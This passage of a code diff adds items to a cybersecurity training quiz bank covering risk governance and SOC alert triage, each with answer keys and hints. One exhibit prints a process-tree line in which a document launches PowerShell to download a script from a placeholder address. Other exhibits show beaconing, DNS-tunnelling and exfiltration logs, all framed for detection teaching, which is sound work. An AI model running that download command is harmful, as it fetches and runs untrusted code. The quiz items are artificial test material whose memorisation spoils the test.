+    q: "A board approves a tolerance of 'no loss above 1M per year' but the cyber team reports a scenario with 4M exposure. What is the right action?",
+    options: ["Lower the reported exposure so that it fits within the appetite, as a rule","Escalate for a decision to treat further or formally accept above appetite, as a rule","Treat appetite as advisory and take no action on the report, in most cases","Wait until the scenario actually occurs before deciding anything, as a rule"],
+    correct: 1, why: "Exceeding appetite needs a documented decision.",
+    hint: "Escalate."
+  },
+  {
+    id: 3562, rank: 4, role: "generalist", topic: "Metric Gaming", difficulty: "EXPERT",
+    q: "Analysts are rewarded for closing tickets quickly. What risk does this create?",
+    options: ["Analyst turnover will fall automatically because targets are clear","Alerts will be generated more often by the detection tools, as a rule","Tickets may be closed prematurely, hiding unresolved issues, in practice","Higher quality investigations will result because analysts work faster"],
+    correct: 2, why: "What you measure shapes behaviour. Correct: tickets may be closed prematurely.",
+    hint: "Incentives."
+  },
+  {
+    id: 3563, rank: 4, role: "generalist", topic: "Supplier Concentration (Tricky)", difficulty: "EXPERT",
+    q: "Most critical services run on one cloud supplier and no exit plan has been tested. How should this be reported?",
+    options: ["As a purchasing matter that has no relevance to security, in most environments","As a technical task that the supplier should solve alone, under typical conditions","As acceptable because the supplier is large and well known, in many situations","As a concentration and resilience risk with owners and a plan to test exit options, as a rule"],
+    correct: 3, why: "Dependence plus untested exit is strategic risk.",
+    hint: "Concentration."
+  },
+  {
+    id: 3564, rank: 4, role: "generalist", topic: "Disclosure Decision", difficulty: "EXPERT",
+    q: "A researcher privately reports a flaw in your product and demands payment under a 7-day deadline. What is the best first step?",
+    options: ["Acknowledge, triage under your disclosure policy and involve legal and communications","Pay immediately to avoid any public attention","Ignore the message because it is clearly extortion","Publicly deny that the flaw exists and name the researcher, although exceptions can occur"],
+    correct: 0, why: "Process-driven handling reduces mistakes. Correct: acknowledge, triage under your disclosure policy.",
+    hint: "Follow the policy."
+  },
+  {
+    id: 3565, rank: 4, role: "generalist", topic: "Privacy Security Conflict", difficulty: "EXPERT",
+    q: "Security wants to log full message content for threat detection. Privacy objects. What is the best resolution?",
+    options: ["Assess necessity and proportionality, and log the minimum data needed with safeguards, as a rule","Privacy always overrides security because it is a legal right, under typical conditions","Security always overrides privacy because threats are real, under typical conditions","Log everything now and decide what to do about it later, under typical conditions"],
+    correct: 0, why: "Balance with documented justification. Correct: assess necessity and proportionality.",
+    hint: "Proportionality."
+  },
+  {
+    id: 3566, rank: 4, role: "generalist", topic: "Scenario Planning Value", difficulty: "EXPERT",
+    q: "Why run a tabletop exercise for a ransomware scenario?",
+    options: ["To prove that attacks can be prevented entirely with enough planning","To replace technical recovery tests with a discussion","To test decisions, roles and communication before a real crisis, as a rule","To identify which employee should be blamed after an incident, as a rule"],
+    correct: 2, why: "Exercises reveal gaps in people and process. Correct: to test decisions, roles.",
+    hint: "Practise decisions."
+  },
+  {
+    id: 3567, rank: 4, role: "generalist", topic: "Investment Prioritisation Exhibit", difficulty: "EXPERT",
+    exhibit: "Option  Cost   Annual loss reduced\nA       120k   150k\nB       40k    120k\nC       20k    25k\nD       200k   160k",
+    q: "Using the table, which investment gives the best risk reduction per cost?",
+    options: ["Option A, because it has the highest total cost on the table","Option C, because it has the lowest loss reduction of all","Option D, because it is the newest technology on the list","Option B, because it removes the most loss per unit of cost"],
+    correct: 3, why: "Compare loss reduced to cost. Match each option to the facts.",
+    hint: "Ratio."
+  },
+  {
+    id: 3568, rank: 4, role: "generalist", topic: "Regulatory Deadline Judgement", difficulty: "EXPERT",
+    q: "A breach may be notifiable but investigation is incomplete as the notification clock runs. What is the best approach?",
+    options: ["Notify nobody at all to avoid giving inaccurate statements","Notify on time with what is known and update as facts emerge, as a rule","Wait until the investigation is fully complete before telling anyone, as a rule","Delegate the decision to whichever analyst is on shift, in practice"],
+    correct: 1, why: "Deadlines usually allow phased reporting. Correct: notify on time with what is known.",
+    hint: "Do not wait."
+  },
+  {
+    id: 3569, rank: 4, role: "generalist", topic: "AI Tool Data Risk", difficulty: "EXPERT",
+    q: "Staff paste confidential contracts into a public AI chatbot. What is the best control set?",
+    options: ["Rely on the chatbot vendor's marketing claims about privacy","Trust staff to judge sensitivity case by case with no guidance, as a general rule","Ban all AI use outright and take no further steps to monitor, in most organisations","Provide an approved tool, set a clear policy and use data loss controls, as a rule"],
+    correct: 3, why: "Offer a safe option and enforce rules. Correct: provide an approved tool.",
+    hint: "Approved tool."
+  },
+  {
+    id: 3570, rank: 4, role: "generalist", type: "multiple-select", topic: "Credible Security Strategy", difficulty: "EXPERT",
+    q: "Which TWO features make a security strategy credible to executives?",
+    options: ["Comparison only with industry headlines","Priorities tied to business risk, as a rule","A long list of tools to be bought","Plans with no timeline, under typical conditions","Measurable outcomes with owners, as a rule"],
+    correct: [1, 4], why: "Strategy links risk, outcomes and accountability.",
+    hint: "Risk and owners."
+  },
+  {
+    id: 3571, rank: 4, role: "generalist", type: "multiple-select", topic: "Crisis Leadership", difficulty: "EXPERT",
+    q: "Which TWO practices improve decisions during a cyber crisis?",
+    options: ["A recorded log of decisions and reasons","Letting everyone approve every action","Avoiding written records to limit liability","Waiting for complete information before acting","Pre-agreed decision rights, as a rule"],
+    correct: [0, 4], why: "Clear authority and records speed good decisions.",
+    hint: "Decide and record."
+  },
+  {
+    id: 3572, rank: 4, role: "generalist", type: "multiple-select", topic: "Third Party Governance", difficulty: "EXPERT",
+    q: "Which TWO actions strengthen oversight of critical suppliers?",
+    options: ["Assume contracts transfer all risk, in most cases","Rely on a one-off onboarding questionnaire, as a rule","Monitor incidents and assurance reports over time, as a rule","Map dependencies and test exit plans","Share all internal data to build trust, as a rule"],
+    correct: [2, 3], why: "Oversight is continuous and tested. Correct includes: map dependencies and test exit plans.",
+    hint: "Ongoing."
+  },
+  {
+    id: 3573, rank: 4, role: "generalist", type: "true-false", topic: "Insurance Replaces Controls", difficulty: "EXPERT",
+    q: "Having cyber insurance removes the need to invest in preventive controls.",
+    options: ["False","True"],
+    correct: 0, why: "Insurance transfers some financial loss but not the risk itself.",
+    hint: "Transfer not removal."
+  },
+  {
+    id: 3574, rank: 4, role: "generalist", type: "true-false", topic: "Residual Risk Definition", difficulty: "EXPERT",
+    q: "Residual risk is the risk that remains after controls are applied.",
+    options: ["False","True"],
+    correct: 1, why: "It is compared with appetite to decide next steps.",
+    hint: "After controls."
+  },
+  {
+    id: 3575, rank: 4, role: "generalist", type: "true-false", topic: "Compliance Equals Security", difficulty: "EXPERT",
+    q: "Passing a compliance audit proves an organisation cannot be breached.",
+    options: ["False","True"],
+    correct: 0, why: "Compliance is a baseline and a point-in-time view.",
+    hint: "Baseline only."
+  },
+  {
+    id: 3576, rank: 0, role: "soc", topic: "Paired Alerts", difficulty: "BEGINNER",
+    q: "A low-severity alert fires on a host that already has a high-severity alert open. What should the analyst do?",
+    options: ["Review both together, because they may be parts of one incident","Assign it to the next shift as routine low-priority work","Wait until the high alert is closed before looking at the low one","Close the low alert because its severity is lower than the open one"],
+    correct: 0, why: "Related alerts on one host can signal a single incident.",
+    hint: "Correlate."
+  },
+  {
+    id: 3577, rank: 0, role: "soc", topic: "Repeated Blocked Connection", difficulty: "BEGINNER",
+    exhibit: "10:00:00 DENY 10.1.4.22 -> 203.0.113.77:443\n10:01:00 DENY 10.1.4.22 -> 203.0.113.77:443\n10:02:00 DENY 10.1.4.22 -> 203.0.113.77:443",
+    q: "Which interpretation of this firewall log is best?",
+    options: ["Blocked traffic is harmless, so these log lines can safely be ignored, in most organisations","The firewall is scanning the external address by itself every minute, under typical conditions","An internal host keeps trying to reach a blocked external address, possibly malware beaconing, as a rule","The firewall is failing because it keeps blocking the same traffic, in most environments"],
+    correct: 2, why: "Regular blocked attempts may show a compromised host.",
+    hint: "Pattern of attempts."
+  },
+  {
+    id: 3578, rank: 0, role: "soc", topic: "Reported Phish Follow Up", difficulty: "BEGINNER",
+    q: "A user reports a phishing email without clicking it. What is the best next action?",
+    options: ["Disable the reporting user's account as a precaution, as a rule","Search for the same message in other mailboxes and remove it","Close the ticket because the user did not click anything at all","Ask the user to forward it to colleagues for a second opinion"],
+    correct: 1, why: "Others may have received it and may click. Correct: search for the same message in other mailboxes.",
+    hint: "Others got it too."
+  },
+  {
+    id: 3579, rank: 0, role: "soc", topic: "Failure Then Success", difficulty: "BEGINNER",
+    exhibit: "03:00:01 FAIL user=admin src=198.51.100.9\n03:00:03 FAIL user=admin src=198.51.100.9\n03:00:05 FAIL user=admin src=198.51.100.9\n03:00:09 OK   user=admin src=198.51.100.9",
+    q: "What is the most important concern in this authentication log?",
+    options: ["Nothing, because the final result is a success and so is fine, as a general rule","A success after several failures from an unusual source may mean a guessed password","The user is simply careful and tried twice before getting in, although exceptions can occur","The log is unreliable because it shows both outcomes together"],
+    correct: 1, why: "A success following failures needs checking.",
+    hint: "Fail then success."
+  },
+  {
+    id: 3580, rank: 0, role: "soc", topic: "Authorised Test Alert", difficulty: "BEGINNER",
+    q: "An authorised red team triggers an alert that correctly detects their tool. How should the alert be classed?",
+    options: ["A false negative, because the testers were not blocked, as a rule","Noise that should be deleted from the SIEM at once","A false positive, because the activity was authorised by the client","A true positive, because the detection worked on real activity, as a rule"],
+    correct: 3, why: "The rule fired correctly; context makes it benign.",
+    hint: "Detection worked."
+  },
+  {
+    id: 3581, rank: 0, role: "soc", topic: "EICAR Alert", difficulty: "BEGINNER",
+    q: "An alert shows the EICAR test string on a laptop. What does it most likely mean?",
+    options: ["A harmless antivirus test file, so check whether someone is testing before treating it as malware, as a rule","A live ransomware sample that has already begun encrypting files, under typical conditions in practice","Proof that the laptop was breached by a determined nation state, under typical conditions in practice","A corrupted operating system file that must be replaced at once, under typical conditions in practice"],
+    correct: 0, why: "EICAR is a safe test pattern. Correct: a harmless antivirus test file.",
+    hint: "Test pattern."
+  },
+  {
+    id: 3582, rank: 0, role: "soc", topic: "Two Hour Offset", difficulty: "BEGINNER",
+    q: "Two systems log the same event two hours apart. What is the most likely cause?",
+    options: ["The SIEM duplicates events by design and shifts their times, as a rule","The event genuinely happened twice, once on each system, in most cases","Different time zones or clock settings between the systems, as a rule","One of the logs has been tampered with by an attacker"],
+    correct: 2, why: "Normalise to a common time before comparing.",
+    hint: "Check time zones."
+  },
+  {
+    id: 3583, rank: 0, role: "soc", topic: "Critical Host Isolation", difficulty: "BEGINNER",
+    q: "The playbook says to isolate an infected host, but it runs a critical payment service. What is best?",
+    options: ["Escalate to the incident lead first, since business impact needs a decision, in most cases","Wait several days to see whether the infection clears itself, under typical conditions","Isolate it immediately and ignore the business impact entirely, in most environments","Skip the step and mark the playbook as complete anyway, although exceptions can occur"],
+    correct: 0, why: "Containment has business consequences. Correct: escalate to the incident lead first.",
+    hint: "Ask first."
+  },
+  {
+    id: 3584, rank: 0, role: "soc", topic: "Old Indicator Hit", difficulty: "BEGINNER",
+    q: "A host connects to an IP that a feed flagged two years ago. What is the best view?",
+    options: ["Treat it as confirmed compromise because the address is on a feed, in practice","Ignore it because old indicators are always stale and useless","Investigate, but weigh the age since the address may have changed hands, in most cases","Block all traffic from the host's whole subnet at once, although exceptions can occur"],
+    correct: 2, why: "Indicator value fades over time.",
+    hint: "Age matters."
+  },
+  {
+    id: 3585, rank: 0, role: "soc", type: "multiple-select", topic: "Escalate a Medium Alert", difficulty: "BEGINNER",
+    q: "Which TWO reasons justify escalating a medium-severity alert?",
+    options: ["It occurred on a Monday, in most cases","It matches another open incident","It involves a privileged account","The alert text is unusually long","The analyst has not seen that rule before"],
+    correct: [1, 2], why: "Privilege and correlation raise real risk. Correct includes: it matches another open incident.",
+    hint: "Risk factors."
+  },
+  {
+    id: 3586, rank: 0, role: "soc", type: "multiple-select", topic: "Stolen Password Evidence", difficulty: "BEGINNER",
+    q: "Which TWO sources best show whether a login used a stolen password?",
+    options: ["VPN or proxy logs showing where the session came from","Authentication logs with source address and MFA result","Backup job logs","Door badge logs from the lobby, under typical conditions","Printer queue logs"],
+    correct: [0, 1], why: "Identity and network logs show origin and method.",
+    hint: "Who and where."
+  },
+  {
+    id: 3587, rank: 0, role: "soc", type: "multiple-select", topic: "False Positive Handling", difficulty: "BEGINNER",
+    q: "Which TWO statements about false positives are correct?",
+    options: ["They prove the rule is useless, as a general rule","They waste analyst time and may hide real alerts","They never occur in well-built systems, as a rule","Any tuning change should be documented, in most cases","They can be fixed by deleting the alert queue"],
+    correct: [1, 3], why: "Tune with records. Correct includes: any tuning change should be documented.",
+    hint: "Document tuning."
+  },
+  {
+    id: 3588, rank: 0, role: "soc", type: "true-false", topic: "Single Failed Login", difficulty: "BEGINNER",
+    q: "A single failed login is a strong indicator of a brute force attack.",
+    options: ["False","True"],
+    correct: 0, why: "One failure is common; patterns matter. So the statement is false.",
+    hint: "Pattern."
+  },
+  {
+    id: 3589, rank: 0, role: "soc", type: "true-false", topic: "Clock Synchronisation Need", difficulty: "BEGINNER",
+    q: "Synchronised clocks help analysts correlate events across devices.",
+    options: ["False","True"],
+    correct: 1, why: "Timelines depend on consistent time. So the statement is true.",
+    hint: "Time."
+  },
+  {
+    id: 3590, rank: 0, role: "soc", type: "true-false", topic: "EDR Alert Certainty", difficulty: "BEGINNER",
+    q: "An EDR alert means the host is definitely compromised.",
+    options: ["False","True"],
+    correct: 0, why: "Alerts need validation. So the statement is false.",
+    hint: "Verify."
+  },
+  {
+    id: 3591, rank: 1, role: "soc", topic: "Process Tree Reading", difficulty: "INTERMEDIATE",
+    exhibit: "explorer.exe\n  WINWORD.EXE invoice.docm\n    cmd.exe /c powershell -c iwr http://203.0.113.5/a.ps1\nsvchost.exe\nMsMpEng.exe",
+    q: "Which event in this process tree is most suspicious?",
+    options: ["The operating system starting its normal background services","The antivirus engine scheduling its regular scan of the disk","The user opening the document from a shared drive in the morning","An office application launching a shell that downloads a script"],
+    correct: 3, why: "Office apps spawning shells is unusual.",
+    hint: "Parent and child."
+  },
+  {
+    id: 3592, rank: 1, role: "soc", topic: "Legitimate Tools Abuse", difficulty: "INTERMEDIATE",
+    q: "Why are built-in administration tools often used in attacks?",
+    options: ["They are the only tools attackers can possibly run on a host","They are trusted, already present and may blend in with normal activity, as a rule","They always run with no user permissions and so are harmless","They cannot be logged by the operating system under any setting, in many situations"],
+    correct: 1, why: "Living off the land avoids new binaries. Correct: they are trusted, already present.",
+    hint: "Already there."
+  },
+  {
+    id: 3593, rank: 1, role: "soc", topic: "Impossible Travel Cause", difficulty: "INTERMEDIATE",
+    q: "Which explanation most likely accounts for an impossible-travel alert for a user who often uses a VPN?",
+    options: ["The user physically travelled faster than any flight allows, as a rule","The account has been deleted and is being recreated, as a general rule","The alert always indicates that ransomware is present","The VPN exit node is in a different country from the user, as a general rule"],
+    correct: 3, why: "VPNs change apparent location.",
+    hint: "Exit location."
+  },
+  {
+    id: 3594, rank: 1, role: "soc", topic: "Short Correlation Window", difficulty: "INTERMEDIATE",
+    q: "A correlation rule requires failures and a success within 10 seconds. Attackers work slowly over hours. What is the effect?",
+    options: ["The rule will raise far too many false positives on normal days","The rule will automatically adapt its window to slow attacks","The rule will miss slow attacks, a false negative risk, as a rule","Slow attacks are blocked at the network layer before reaching it, as a rule"],
+    correct: 2, why: "Windows must fit attacker behaviour. Correct: the rule will miss slow attacks.",
+    hint: "Too narrow."
+  },
+  {
+    id: 3595, rank: 1, role: "soc", topic: "Large Upload Proxy Log", difficulty: "INTERMEDIATE",
+    exhibit: "02:11:05 user=svc_report ua=python-requests PUT https://files.example-storage.net/up 2.1GB\n12:30:44 user=j.lee ua=Chrome GET https://news.example.com 90KB",
+    q: "Which finding in this proxy log is most concerning?",
+    options: ["A scripting client uploading a large volume to a cloud storage site at night, as a rule","A browser loading a news site during the lunch break","A user visiting the intranet portal in the early morning, in many situations","An update client downloading routine patches from the vendor, in practice"],
+    correct: 0, why: "Unusual client, volume and time suggest exfiltration.",
+    hint: "Odd combination."
+  },
+  {
+    id: 3596, rank: 1, role: "soc", topic: "Broad Exclusion Danger", difficulty: "INTERMEDIATE",
+    q: "To cut noise a analyst excludes an entire user group from a rule. What is the main risk?",
+    options: ["The rule will begin alerting on every user in the whole company","Attacks using those accounts will no longer be detected, as a rule","The group's passwords will expire sooner than other users, as a rule","The SIEM will lose its stored logs when the group is excluded"],
+    correct: 1, why: "Broad exclusions create blind spots.",
+    hint: "Blind spot."
+  },
+  {
+    id: 3597, rank: 1, role: "soc", topic: "Unknown Hash Conclusion", difficulty: "INTERMEDIATE",
+    q: "A file hash is unknown to all threat intelligence sources. What conclusion is most defensible?",
+    options: ["The file is definitely safe because no source has flagged it, although exceptions can occur","Nothing about safety, since new or targeted malware may have no reputation yet, as a rule","The hash was calculated incorrectly and must be recalculated, under typical conditions","The file is definitely malware because nobody has seen it"],
+    correct: 1, why: "Absence of evidence is not proof. Correct: nothing about safety.",
+    hint: "Unknown is not safe."
+  },
+  {
+    id: 3598, rank: 1, role: "soc", topic: "Macro Attachment Handling", difficulty: "INTERMEDIATE",
+    q: "A suspicious attachment contains macros. What is the safest way to learn what it does?",
+    options: ["Open it on the analyst's normal workstation and watch carefully, as a rule","Rename the file and email it to the whole team to compare","Ask the recipient to open it and report back what happens, as a rule","Detonate it in an isolated sandbox and review the behaviour, as a rule"],
+    correct: 3, why: "Analyse in isolation. Correct: detonate it in an isolated sandbox.",
+    hint: "Sandbox."
+  },
+  {
+    id: 3599, rank: 1, role: "soc", topic: "Received Header Order", difficulty: "INTERMEDIATE",
+    q: "In a raw email header, which Received line shows the earliest hop?",
+    options: ["The bottom-most Received line","The line nearest the Subject field in the header, as a rule","The top-most Received line, because it was written first","The line with the shortest hostname in the header, as a rule"],
+    correct: 0, why: "Each server adds its line on top, so read upwards.",
+    hint: "Bottom up."
+  },
+  {
+    id: 3600, rank: 1, role: "soc", type: "multiple-select", topic: "Strong Detection Practice", difficulty: "INTERMEDIATE",
+    q: "Which TWO practices make a detection rule more reliable?",
+    options: ["Include context such as asset criticality","Deploy it without testing to move fast","Test it on historical data, as a rule","Rely on one indicator only, as a rule","Disable all logging for noise"],
+    correct: [0, 2], why: "Test and add context. Correct includes: test it on historical data.",
+    hint: "Test."
+  },
+  {
+    id: 3601, rank: 1, role: "soc", type: "multiple-select", topic: "Lateral Movement Evidence", difficulty: "INTERMEDIATE",
+    q: "Which TWO findings most strongly suggest lateral movement?",
+    options: ["A patch server contacting the vendor, under typical conditions in practice","A user browsing the intranet, under typical conditions in practice","Remote service execution from one workstation to another","A user opening email in the morning, under typical conditions in practice","A workstation authenticating to many servers it never used before, as a rule"],
+    correct: [2, 4], why: "New peer authentication and remote execution are classic signs.",
+    hint: "Peer to peer."
+  },
+  {
+    id: 3602, rank: 1, role: "soc", type: "multiple-select", topic: "Containment Options", difficulty: "INTERMEDIATE",
+    q: "Which TWO are valid containment actions for a suspected compromised account?",
+    options: ["Send the user a message asking them to log out, in practice","Wait to see what the attacker does, under typical conditions","Force a password reset and revoke active sessions, as a rule","Disable the account while preserving logs","Delete the account and its logs immediately, as a general rule"],
+    correct: [2, 3], why: "Cut access while preserving evidence.",
+    hint: "Revoke."
+  },
+  {
+    id: 3603, rank: 1, role: "soc", type: "true-false", topic: "Sigma Portability", difficulty: "INTERMEDIATE",
+    q: "A Sigma rule can be converted for different SIEM products.",
+    options: ["False","True"],
+    correct: 1, why: "Sigma is vendor neutral. So the statement is true.",
+    hint: "Portable."
+  },
+  {
+    id: 3604, rank: 1, role: "soc", type: "true-false", topic: "Low Volume Means Safe", difficulty: "INTERMEDIATE",
+    q: "Low-volume outbound traffic cannot be data exfiltration.",
+    options: ["False","True"],
+    correct: 0, why: "Slow exfiltration can use small amounts. So the statement is false.",
+    hint: "Low and slow."
+  },
+  {
+    id: 3605, rank: 1, role: "soc", type: "true-false", topic: "Block List Certainty", difficulty: "INTERMEDIATE",
+    q: "Blocking an indicator on a feed is always safe because feeds are accurate.",
+    options: ["False","True"],
+    correct: 0, why: "Feeds contain errors and aged data. So the statement is false.",
+    hint: "Verify."
+  },
+  {
+    id: 3606, rank: 2, role: "soc", topic: "Beacon Jitter Reading", difficulty: "ADVANCED",
+    exhibit: "Dest 198.51.100.40  intervals(s): 300, 301, 299, 300, 302\nBytes out: 212, 212, 213, 212, 212",
+    q: "Which conclusion about these connection intervals is best supported?",
+    options: ["The traffic is a large download because the byte counts are small","The pattern proves that data theft has already occurred, as a general rule","The near-constant interval suggests automated beaconing with small jitter","The user is browsing manually because the intervals vary slightly"],
+    correct: 2, why: "Regular timing suggests automation, not proof of theft.",
+    hint: "Regular intervals."
+  },
+  {
+    id: 3607, rank: 2, role: "soc", topic: "Service Install Persistence", difficulty: "ADVANCED",
+    q: "A new service points to an unsigned binary in a temporary folder and starts at boot. What is the best assessment?",
+    options: ["A printer driver installation, which is always safe on a laptop","A sign of a failing disk that needs replacing soon, in practice","Normal behaviour for operating system updates on a patched host","A likely persistence mechanism that needs investigation"],
+    correct: 3, why: "Services running from temp paths are suspicious.",
+    hint: "Path and signature."
+  },
+  {
+    id: 3608, rank: 2, role: "soc", topic: "Cloud Key Exposure (Tricky)", difficulty: "ADVANCED",
+    q: "A cloud access key appears in a public code repository. What is the best first action?",
+    options: ["Delete the commit from the repository and assume the key is safe","Change the key's name in the repository and leave it active, as a rule","Revoke or rotate the key immediately, then review its activity logs","Wait to see whether anyone actually uses the exposed key, as a rule"],
+    correct: 2, why: "Exposed keys are abused quickly. Correct: revoke or rotate the key immediately.",
+    hint: "Revoke."
+  },
+  {
+    id: 3609, rank: 2, role: "soc", topic: "Hunting Hypothesis Quality", difficulty: "ADVANCED",
+    q: "Which hunting hypothesis is best formed?",
+    options: ["There may be some attackers in the network somewhere, under typical conditions in practice","Attackers use scheduled tasks for persistence, so we will query task creation events on servers","We will look at everything and see what appears, under typical conditions in practice","We hope to find a threat before the next audit arrives, under typical conditions in practice"],
+    correct: 1, why: "A hypothesis names behaviour and data. Correct: attackers use scheduled tasks for persistence.",
+    hint: "Behaviour and data."
+  },
+  {
+    id: 3610, rank: 2, role: "soc", topic: "Alert Fatigue Cause (Tricky)", difficulty: "ADVANCED",
+    q: "Analysts ignore a rule that produces hundreds of low-value alerts daily. What is the best fix?",
+    options: ["Tune or retire the rule using data and keep a record of the change","Raise the threshold until the rule never fires at all, as a rule","Tell analysts to work faster and clear the queue each day","Disable all alerts of that severity across the environment, as a rule"],
+    correct: 0, why: "Reduce noise without losing coverage. Correct: tune or retire the rule using data.",
+    hint: "Tune with data."
+  },
+  {
+    id: 3611, rank: 2, role: "soc", topic: "Evidence Before Reboot (Tricky)", difficulty: "ADVANCED",
+    q: "A suspected compromised server may hold the attacker's tools in memory. What is best?",
+    options: ["Capture memory if justified before any reboot, and document the steps, as a general rule","Reboot first to clear the infection from the server, although exceptions can occur","Disconnect the power and discard the server immediately, in most organisations","Reinstall the operating system before collecting any evidence, in most cases"],
+    correct: 0, why: "Volatile evidence is lost on restart. Correct: capture memory if justified before any reboot.",
+    hint: "Memory first."
+  },
+  {
+    id: 3612, rank: 2, role: "soc", topic: "DNS Log Pattern", difficulty: "ADVANCED",
+    exhibit: "a9f3k2x8q1z7m4p0w6e5r2t8y1u3.cdn-sync.example TXT\np0o9i8u7y6t5r4e3w2q1a2s3d4f5g6.cdn-sync.example TXT\nm1n2b3v4c5x6z7l8k9j0h1g2f3d4s5.cdn-sync.example TXT",
+    q: "Which pattern in these DNS queries suggests tunnelling?",
+    options: ["Short lookups of the corporate mail server every few minutes, as a general rule","Long random-looking subdomains of one domain queried at high volume, as a rule","Occasional lookups of a popular search engine by users, under typical conditions","Regular lookups of the internal domain controller by hosts, as a general rule"],
+    correct: 1, why: "Encoded data appears in query names.",
+    hint: "Long and random."
+  },
+  {
+    id: 3613, rank: 2, role: "soc", topic: "Severity Versus Priority", difficulty: "ADVANCED",
+    q: "An alert is rated high severity on a decommissioned test server with no data. How should it be handled?",
+    options: ["Treat it as top priority because the severity says high","Escalate it to the board as a critical incident at once, although exceptions can occur","Verify context and likely reduce its priority, since business impact is low, as a rule","Ignore it permanently with no record that it was reviewed, although exceptions can occur"],
+    correct: 2, why: "Priority combines severity with asset context. Correct: verify context and likely reduce its priority.",
+    hint: "Context."
+  },
+  {
+    id: 3614, rank: 2, role: "soc", topic: "SOAR Autoblock Risk", difficulty: "ADVANCED",
+    q: "A SOAR playbook automatically disables any account that triggers a rule. What is the main risk?",
+    options: ["The playbook will run more slowly as accounts increase, although exceptions can occur","Attackers will gain more access because the playbook is slow, in most environments","Logs will stop being collected while accounts are disabled, in most environments","Legitimate users or service accounts could be locked out, causing outages, as a rule"],
+    correct: 3, why: "Disruptive automation needs safeguards.",
+    hint: "Approval."
+  },
+  {
+    id: 3615, rank: 2, role: "soc", type: "multiple-select", topic: "Cloud Sign In Triage", difficulty: "ADVANCED",
+    q: "Which TWO details most help decide whether a cloud sign-in alert is malicious?",
+    options: ["The colour of the console theme, in most environments","Whether MFA was satisfied and by which method, as a rule","The time the alert was generated by the SIEM, as a rule","Whether the device and location are new for the user","The length of the user's password"],
+    correct: [1, 3], why: "Authentication context shows risk.",
+    hint: "Method and novelty."
+  },
+  {
+    id: 3616, rank: 2, role: "soc", type: "multiple-select", topic: "Ransomware Early Signals", difficulty: "ADVANCED",
+    q: "Which TWO behaviours may precede ransomware encryption?",
+    options: ["Attempts to delete or disable backups, as a rule","Routine daily backup completing, although exceptions can occur","A user opening a spreadsheet, in most cases and in normal conditions","A user changing a desktop picture","Mass credential dumping or admin tool use on many hosts, as a rule"],
+    correct: [0, 4], why: "Attackers prepare by removing recovery and gaining access.",
+    hint: "Prep work."
+  },
+  {
+    id: 3617, rank: 2, role: "soc", type: "multiple-select", topic: "Good SOAR Controls", difficulty: "ADVANCED",
+    q: "Which TWO safeguards should surround automated response?",
+    options: ["Approval for disruptive actions","Unlimited permissions for every playbook","An audit trail of automated steps, as a rule","No logging to save space, in most organisations","Automatic action on any low-confidence alert"],
+    correct: [0, 2], why: "Automation needs oversight. Correct includes: approval for disruptive actions.",
+    hint: "Approval and logs."
+  },
+  {
+    id: 3618, rank: 2, role: "soc", type: "true-false", topic: "Packet Capture Encryption", difficulty: "ADVANCED",
+    q: "Packet capture of HTTPS traffic always reveals the page content.",
+    options: ["False","True"],
+    correct: 0, why: "Content is encrypted, though metadata remains. So the statement is false.",
+    hint: "Encrypted."
+  },
+  {
+    id: 3619, rank: 2, role: "soc", type: "true-false", topic: "Memory Volatility", difficulty: "ADVANCED",
+    q: "Evidence in RAM is lost when power is removed.",
+    options: ["False","True"],
+    correct: 1, why: "RAM is volatile. So the statement is true.",
+    hint: "Volatile."
+  },
+  {
+    id: 3620, rank: 2, role: "soc", type: "true-false", topic: "Enrichment Value (Tricky)", difficulty: "ADVANCED",
+    q: "Adding asset criticality to an alert can improve triage decisions.",
+    options: ["False","True"],
+    correct: 1, why: "Context changes priority. So the statement is true.",
+    hint: "Context."
+  },
+  {
+    id: 3621, rank: 3, role: "soc", topic: "Detection Coverage Claim", difficulty: "EXPERT",
+    q: "A vendor claims 90% ATT&CK coverage. What is the best validation?",
+    options: ["Count the number of rules and divide them by the techniques, although exceptions can occur","Assume coverage whenever the tool's name appears in the matrix, although exceptions can occur","Accept the claim because the vendor is a reputable supplier, as is common in many organisations","Test each claimed detection with simulated activity and check telemetry availability, in practice"],
+    correct: 3, why: "Coverage must be proven. Correct: test each claimed detection.",
+    hint: "Test it."
+  },
+  {
+    id: 3622, rank: 3, role: "soc", topic: "Purple Team Outcome", difficulty: "EXPERT",
+    q: "After a purple team exercise the report lists activities that were seen but not alerted. What is the best next step?",
+    options: ["Create or tune detections for those behaviours and retest","Ask the red team to stop testing until the next quarter","Reduce logging to cut the cost of storing such events, as a rule","Mark the exercise as passed because the activity was observed"],
+    correct: 0, why: "Observed but unalerted means detection gap. Correct: create or tune detections for those behaviours.",
+    hint: "Fix and retest."
+  },
+  {
+    id: 3623, rank: 3, role: "soc", topic: "Normalisation Value", difficulty: "EXPERT",
+    q: "Why normalise logs to a common schema?",
+    options: ["It encrypts the logs while they travel to the SIEM","It makes logs smaller by deleting differing fields from events, in practice","One detection can work across different products with consistent field names, as a rule","It removes the need to retain raw logs after normalisation, as a general rule"],
+    correct: 2, why: "Consistent fields enable reuse. Correct: one detection can work across different products.",
+    hint: "Common fields."
+  },
+  {
+    id: 3624, rank: 3, role: "soc", topic: "Retention Trade Off", difficulty: "EXPERT",
+    q: "Authentication logs are kept for seven days. A breach is found after three weeks. What is the main issue?",
+    options: ["Logs will be easier to search because they are fewer","Evidence of initial access may already be gone","The breach cannot be real if the logs are missing","Storage costs will be too high after three weeks"],
+    correct: 1, why: "Retention must match dwell time. Correct: evidence of initial access may already be gone.",
+    hint: "Too short."
+  },
+  {
+    id: 3625, rank: 3, role: "soc", topic: "Insider Detection Design (Tricky)", difficulty: "EXPERT",
+    q: "Which design best detects insider data theft while protecting privacy?",
+    options: ["Focus on high-risk data and actions with documented policy and oversight, as a rule","Record every employee's screen continuously and keep it forever, as a rule","Detect nothing at all to avoid every privacy complaint","Allow managers to read any employee's messages on request, in practice"],
+    correct: 0, why: "Proportionate monitoring. Correct: focus on high-risk data.",
+    hint: "Targeted."
+  },
+  {
+    id: 3626, rank: 3, role: "soc", topic: "Telemetry Gap Exhibit", difficulty: "EXPERT",
+    exhibit: "Source          Last event\nDC01            2 min ago\nVPN-GW          3 days ago\nPayroll-DB      11 days ago\nProxy           1 min ago",
+    q: "Which conclusion is best supported by this onboarding report?",
+    options: ["Detection coverage is complete because events are arriving, as is common in many organisations","All sources are healthy because the SIEM itself is running, although exceptions can occur","The silent sources are low value and can be ignored, as is common in many organisations","Several critical sources are silent, so detections depending on them are blind, as a rule"],
+    correct: 3, why: "No data means no detection. Correct: several critical sources are silent.",
+    hint: "Silent sources."
+  },
+  {
